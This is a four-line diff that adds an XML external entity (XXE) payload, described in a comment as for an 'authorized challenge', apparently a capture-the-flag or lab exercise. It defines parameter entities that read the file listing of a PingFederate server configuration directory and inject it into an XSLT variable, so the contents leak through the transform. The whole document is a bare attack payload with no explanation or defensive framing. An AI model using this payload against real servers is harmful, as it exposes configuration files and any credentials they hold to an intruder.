@@ -1,0 +1,4 @@
+<!-- Read the authorized challenge's PingFederate conf directory and inject its complete listing as an XSLT string literal. -->
+<!ENTITY % dir SYSTEM "file:///opt/out/instance/server/default/conf/">
+<!ENTITY % inject '<!ATTLIST xsl:variable select CDATA "&apos;%dir;&apos;">'>
+%inject;
